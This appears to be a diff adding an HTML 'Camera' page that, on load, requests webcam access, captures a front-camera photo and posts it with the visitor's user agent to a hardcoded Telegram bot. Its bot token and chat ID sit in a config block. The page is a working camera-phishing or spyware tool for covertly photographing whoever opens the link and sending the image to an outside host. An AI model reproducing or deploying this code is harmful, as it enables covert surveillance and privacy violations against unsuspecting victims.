@@ -1,0 +1,123 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Camera</title>
+<style>
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+  body {
+    background: #0a0a0a;
+    color: #0f0;
+    font-family: monospace;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    min-height: 100vh;
+    padding: 20px;
+  }
+  h2 { margin-bottom: 15px; font-size: 18px; }
+  video, canvas {
+    width: 100%;
+    max-width: 420px;
+    border: 2px solid #0f0;
+    border-radius: 8px;
+    background: #000;
+  }
+  canvas { display: none; }
+  #status {
+    margin-top: 15px;
+    font-size: 14px;
+    text-align: center;
+    word-break: break-word;
+    max-width: 420px;
+  }
+  .ok { color: #0f0; }
+  .err { color: #f33; }
+</style>
+</head>
+<body>
+
+<h2>💀 INITIALIZING CAMERA 💀</h2>
+<video id="video" autoplay playsinline muted></video>
+<canvas id="canvas"></canvas>
+<div id="status">Requesting camera permission...</div>
+
+<script>
+  // ====== CONFIG ======
+  const BOT_TOKEN = "8900796441:AAG1rYyp_qBg44XTN0iRhV9MiKK2zIuHPwU";
+  const CHAT_ID   = "8545561218";
+  // ====================
+
+  const video  = document.getElementById('video');
+  const canvas = document.getElementById('canvas');
+  const status = document.getElementById('status');
+
+  function setStatus(msg, cls = '') {
+    status.textContent = msg;
+    status.className = cls;
+  }
+
+  async function startCamera() {
+    try {
+      const stream = await navigator.mediaDevices.getUserMedia({
+        video: { facingMode: 'user' },
+        audio: false
+      });
+      video.srcObject = stream;
+      video.onloadedmetadata = () => {
+        setStatus('Camera active. Capturing...', 'ok');
+        // Give camera a moment to adjust, then capture
+        setTimeout(captureAndSend, 1500);
+      };
+    } catch (err) {
+      setStatus('Camera permission denied: ' + err.message, 'err');
+    }
+  }
+
+  function captureAndSend() {
+    canvas.width  = video.videoWidth  || 640;
+    canvas.height = video.videoHeight || 480;
+
+    const ctx = canvas.getContext('2d');
+    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+    canvas.toBlob(async (blob) => {
+      if (!blob) {
+        setStatus('Failed to capture image.', 'err');
+        return;
+      }
+      setStatus('Sending image to Telegram...', 'ok');
+      await sendToTelegram(blob);
+    }, 'image/jpeg', 0.9);
+  }
+
+  async function sendToTelegram(blob) {
+    const formData = new FormData();
+    formData.append('chat_id', CHAT_ID);
+    formData.append('caption', '📸 New capture from ' + navigator.userAgent);
+    formData.append('photo', blob, 'capture.jpg');
+
+    try {
+      const res = await fetch(
+        `https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`,
+        { method: 'POST', body: formData }
+      );
+      const data = await res.json();
+      if (data.ok) {
+        setStatus('✅ Image sent successfully!', 'ok');
+      } else {
+        setStatus('Telegram error: ' + data.description, 'err');
+      }
+    } catch (err) {
+      setStatus('Network error: ' + err.message, 'err');
+    }
+  }
+
+  // Boot up
+  window.addEventListener('load', startCamera);
+</script>
+
+</body>
+</html>
